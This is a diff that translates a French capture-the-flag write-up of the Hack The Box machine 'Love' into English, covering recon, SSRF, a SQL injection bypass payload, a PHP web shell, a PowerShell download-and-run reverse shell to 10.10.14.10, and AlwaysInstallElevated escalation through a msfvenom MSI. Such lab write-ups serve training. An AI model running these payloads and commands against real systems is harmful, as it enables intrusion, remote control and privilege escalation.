@@ -36,19 +36,19 @@ layout:
 
 ## Reconnaissance:
 
-**Création de l'espace de travail :**
+**Workspace Setup:**
 
-Nous établirons notre espace de travail en créant trois dossiers pour stocker les contenus importants, les exploits et les résultats de la reconnaissance à l'aide de Nmap.
+Set up the workspace by creating three folders to store important content, exploits, and Nmap reconnaissance results.
 
 <figure><img src="../../../.gitbook/assets/image (1199).png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Vérification de la Connectivité VPN**
+**VPN Connectivity Check**
 
-Vérification de la connexion VPN pour assurer une communication stable avec la machine cible.
+Check VPN connectivity to ensure stable communication with the target machine.
 
 <figure><img src="../../../.gitbook/assets/image (1200).png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Recherche des ports ouverts avec Nmap :** Exploration des ports ouverts et exportation dans le fichier "allPorts" dans le répertoire Nmap :
+**Open Port Discovery with Nmap:** Exploring open ports and exporting in the "allPorts" file in the Nmap directory:
 
 ```bash
 nmap -p- --open -sS --min-rate 5000 -vvv -n -Pn 10.10.10.239 -oG allPorts
@@ -56,11 +56,11 @@ nmap -p- --open -sS --min-rate 5000 -vvv -n -Pn 10.10.10.239 -oG allPorts
 
 <figure><img src="../../../.gitbook/assets/image (1201).png" alt=""><figcaption></figcaption></figure>
 
-**Analyse des ports ouverts avec extractport :** Utilisation de la fonction extractport pour afficher de manière synthétique les ports ouverts et les copier dans le presse-papiers.
+**Analysis of open ports with extractport:** Use of the extractport function to in a concise format display open ports and copy them to the clipboard.
 
 <figure><img src="../../../.gitbook/assets/image (1202).png" alt=""><figcaption></figcaption></figure>
 
-**Scan de la version des ports avec Nmap :** Utilisation de Nmap pour scanner la version des ports et extraction des informations dans le fichier "targeted" :
+**Scan version of ports with Nmap:** Using Nmap to scan version of ports and extract information in "targeted" file:
 
 ```bash
 nmap -sCV -p80,135,139,443,445,3306,5000,5040,5985,5986,7680,47001,49664,49665,49666,49667,49668,49669,49670 10.10.10.239 -oN targeted
@@ -70,13 +70,13 @@ nmap -sCV -p80,135,139,443,445,3306,5000,5040,5985,5986,7680,47001,49664,49665,4
 
 <div data-full-width="true"><figure><img src="../../../.gitbook/assets/image (1205).png" alt=""><figcaption></figcaption></figure></div>
 
-Pour résoudre les noms de domaine en adresses IP via DNS, on insère dans le fichier `/etc/hosts` le nom de domaine associé à son adresse IP
+To resolve domain names to IP addresses via DNS, the domain name associated with its IP address is inserted into the `/etc/hosts` file
 
 <figure><img src="../../../.gitbook/assets/image (1206).png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Recherche de répertoires :**
+**Search for directories:**
 
-Nous utilisons Gobuster pour rechercher des répertoires sur le site:
+We use Gobuster to search for directories on the site:
 
 ```bash
 gobuster dir -u http://love.htb -w /usr/share/SecLists/Discovery/Web-Content/directory-list-2.3-medium.txt -t 100
@@ -84,17 +84,17 @@ gobuster dir -u http://love.htb -w /usr/share/SecLists/Discovery/Web-Content/dir
 
 <figure><img src="../../../.gitbook/assets/image (1207).png" alt=""><figcaption></figcaption></figure>
 
-Dans le répertoire `admin`, nous découvrons un panneau de gestion.
+In the `admin` directory, we discover a management panel.
 
 <figure><img src="../../../.gitbook/assets/image (1212).png" alt=""><figcaption></figcaption></figure>
 
-## Exploitation du Voting System :
+## Voting System Exploitation :
 
-Dans ce cas, il existe deux manières d'exploiter le panneau de gestion du Voting System :
+In this case, there are two ways to operate the Voting System management panel:
 
 ### 1. Vulnerability SSRF:
 
-Le port 443 révèle un sous-domaine `staging.love.htb` que nous ajoutons à notre fichier `/etc/hosts`.
+Port 443 reveals a `staging.love.htb` subdomain that we add to our `/etc/hosts` file.
 
 <figure><img src="../../../.gitbook/assets/image (1223).png" alt="" width="563"><figcaption></figcaption></figure>
 
@@ -102,19 +102,19 @@ Ce site permet d’effectuer des scans de sites via une URL.
 
 <figure><img src="../../../.gitbook/assets/image (1224).png" alt=""><figcaption></figcaption></figure>
 
-En scannant `localhost:5000` (inaccessible de l’extérieur), nous découvrons des identifiants :
+By scanning `localhost:5000` (not available from outside), we discover credentials:
 
 `admin: @LoveIsInTheAir!!!!`
 
 <figure><img src="../../../.gitbook/assets/image (1225).png" alt=""><figcaption></figcaption></figure>
 
-Note : À l’extérieur, le message "_You don't have permission to access this resource_." est affiché, bloquant ainsi l’accès.
+Note: Outside, the message " You don't have permission to access this resource." is displayed, blocking access.
 
 <figure><img src="../../../.gitbook/assets/image (1226).png" alt="" width="563"><figcaption></figcaption></figure>
 
 ### **2. Vulnerability SQL Injection (**[**SQLi**](../../../web/sql-injection/)**) :**
 
-Avec `searchsploit`, nous recherchons des vulnérabilités spécifiques au Voting System et trouvons le payload suivant :
+With `searchsploit` we look for specific Voting System vulnerabilities and find the following payload:
 
 <figure><img src="../../../.gitbook/assets/image (1214).png" alt=""><figcaption></figcaption></figure>
 
@@ -122,7 +122,7 @@ Avec `searchsploit`, nous recherchons des vulnérabilités spécifiques au Votin
 
 `login=yea&password=admin&username=dsfgdf' UNION SELECT 1,2,"$2y$12$jRwyQyXnktvFrlryHNEhXOeKQYX7/5VK2ZdfB9f/GcJLuPahJWZ9K",4,5,6,7 from INFORMATION_SCHEMA.SCHEMATA;-- -`
 
-En utilisant Burp Suite, nous accédons au dashboard.
+Using Burp Suite, we access the dashboard.
 
 <figure><img src="../../../.gitbook/assets/image (1216).png" alt=""><figcaption></figcaption></figure>
 
@@ -130,7 +130,7 @@ En utilisant Burp Suite, nous accédons au dashboard.
 
 ## Vulnerability Upload Files:
 
-Une fois dans le dashboard, une option permet de créer un nouvel utilisateur. Nous créons un fichier `cmd.php` qui permettra d’exécuter des commandes sur le serveur :
+Once in the dashboard, an option allows you to create a new user. We create a `cmd.php` file to run commands on the server:
 
 <figure><img src="../../../.gitbook/assets/image (1217).png" alt=""><figcaption></figcaption></figure>
 
@@ -142,7 +142,7 @@ echo "<pre>" . shell_exec($_REQUEST['cmd']) . "</pre>";
 
 <figure><img src="../../../.gitbook/assets/image (1218).png" alt="" width="482"><figcaption></figcaption></figure>
 
-Le panneau n’applique aucune vérification de sécurité, nous permettant d'injecter des commandes (e.g., `whoami`). En testant une commande de ping, nous vérifions la connexion :
+The panel does not apply any security checks, allowing us to inject commands (e.g., `whoami`). By testing a ping command, we check the connection:
 
 <figure><img src="../../../.gitbook/assets/image (1219).png" alt=""><figcaption></figcaption></figure>
 
@@ -152,17 +152,17 @@ on va voir si il peut lancer un ping
 <strong>tcpdump -i tun0 icmp
 </strong></code></pre>
 
-Comme nous recevons la réponse, nous confirmons la possibilité d’exécuter des commandes sur la machine cible
+As we receive the answer, we confirm the possibility to execute commands on the target machine
 
 <figure><img src="../../../.gitbook/assets/image (1220).png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Exécution d'une commande Powershell pour un reverse shell**
+**PowerShell command for shell reverse**
 
-Une fois que nous voyons que nous pouvons exécuter des commandes, nous allons télécharger dans notre équipe le script `PS.ps1`.
+Once we see that we can execute commands, we will download the `PS.ps1` script to our team.
 
 {% embed url="https://raw.githubusercontent.com/samratashok/nishang/refs/heads/master/Shells/Invoke-PowerShellTcp.ps1" %}
 
-À la fin du script, nous ajoutons la ligne suivante :
+At the end of the script, we add the following line:
 
 ```bash
 Invoke-PowerShellTcp -Reverse -IPAddress 10.10.14.10 -Port 4444
@@ -170,13 +170,13 @@ Invoke-PowerShellTcp -Reverse -IPAddress 10.10.14.10 -Port 4444
 
 <figure><img src="../../../.gitbook/assets/image (1221).png" alt=""><figcaption></figcaption></figure>
 
-Nous allons créer un serveur web avec le script `PS.ps1`
+We will create a web server with the `PS.ps1` script
 
 ```bash
 python3 -m http.server 80
 ```
 
-Ensuite, nous allons modifier la commande pour pointer vers notre serveur web :
+Then we will modify the command to point to our web server:
 
 {% code overflow="wrap" %}
 ```bash
@@ -184,7 +184,7 @@ powershell "IEX(New-Object Net.WebClient).downloadString('http://10.10.14.10/PS.
 ```
 {% endcode %}
 
-Finalement, nous nous mettons en écoute sur le port 4444 :
+Finally, we listen to port 4444:
 
 ```bash
 rlwrap nc -nlvp 4444
@@ -198,13 +198,13 @@ rlwrap nc -nlvp 4444
 
 ## Privilege Escalation:
 
-### **Reconnaissance avec WIN-peacex64.exe** <a href="#reconnaissance-avec-win-peacex64.exe" id="reconnaissance-avec-win-peacex64.exe"></a>
+### **Recognition with WIN-peacex64.exe** <a href="#reconnaissance-avec-win-peacex64.exe" id="reconnaissance-avec-win-peacex64.exe"></a>
 
-Pour effectuer une élévation de privilèges sur un serveur Windows, nous allons d'abord utiliser l'outil de reconnaissance `winPEAS`.
+To perform an elevation of privileges on a Windows server, we will first use the `winPEAS` recognition tool.
 
 {% embed url="https://github.com/peass-ng/PEASS-ng/releases/tag/20220214" %}
 
-Téléchargement de l'outil de reconnaissance WIN-peacex64.exe.
+Downloading the WIN-peacex64.exe recognition tool.
 
 ```purebasic
 certutil.exe -f -urlcache -split http://10.10.14.10/winPEASx64.exe winPeas.exe
@@ -220,22 +220,22 @@ certutil.exe -f -urlcache -split http://10.10.14.10/winPEASx64.exe winPeas.exe
 
 ### Checking AlwaysInstallElevated
 
-L'outil `winPEAS` vérifie divers paramètres de sécurité sur le système. Nous nous intéressons particulièrement à la clé de registre `AlwaysInstallElevated`. Si cette clé est définie sur `1` dans `HKLM` (HKEY\_LOCAL\_MACHINE), cela indique que tous les fichiers `.msi` peuvent être installés avec des privilèges élevés, ce qui constitue une vulnérabilité.
+The `winPEAS` tool checks various system security settings. We are particularly interested in the `AlwaysInstallElevated` registry key. If this key is set to `1` in `HKLM` (HKEY\ LOCAL\ MACHINE), this indicates that all `.msi` files can be installed with high privileges, which is a vulnerability.
 
 <figure><img src="../../../.gitbook/assets/image (2332).png" alt=""><figcaption></figcaption></figure>
 
 {% embed url="https://book.hacktricks.xyz/windows-hardening/windows-local-privilege-escalation#alwaysinstallelevated" %}
 
-**Création d'un fichier .msi pour obtenir un reverse shell**
+**Create a.msi file to get a shell reverse**
 
-Pour tirer parti de cette vulnérabilité, nous allons créer un fichier `.msi` qui, une fois exécuté, nous fournira un reverse shell. Nous utilisons `msfvenom` pour générer ce fichier :
+To take advantage of this vulnerability, we will create a `.msi` file that, once executed, will provide us with a shell reverse. We use `msfvenom` to generate this file:
 
 ```bash
 msfvenom -p windows/x64/shell_reverse_tcp LHOST=10.10.14.10 LPORT=443 --platform windows -a x64 -f msi -o reverse.msi
 ```
 
-**Transfert du fichier .msi**\
-Après avoir créé le fichier, nous devons le transférer sur la machine cible :
+**Transfer from.msi**\ file
+After creating the file, we must transfer it to the target machine:
 
 ```bash
 certutil.exe -f -urlcache -split http://10.10.14.10/reverse.msi reverse.msi
@@ -243,15 +243,15 @@ certutil.exe -f -urlcache -split http://10.10.14.10/reverse.msi reverse.msi
 
 <figure><img src="../../../.gitbook/assets/image (2333).png" alt=""><figcaption></figcaption></figure>
 
-**Écoute sur le port 443**\
-Avant d'exécuter le fichier `.msi`, nous devons nous mettre en écoute sur le port que nous avons spécifié. Utilisons `nc` (netcat) pour cela :
+**Listen to port 443**\
+Before running the `.msi` file, we must listen to the port we have specified. Let's use `nc` (netcat) for this:
 
 ```powershell
 rlwrap nc -nlvp 443
 ```
 
-**Exécution de la commande d'installation**\
-Enfin, nous exécutons le fichier `.msi` en utilisant `msiexec`, ce qui déclenche l'installation silencieuse :
+**Installation command execution**\
+Finally, we run the `.msi` file using `msiexec`, which triggers the silent installation:
 
 ```powershell
 msiexec /quiet /qn /i reverse.msi
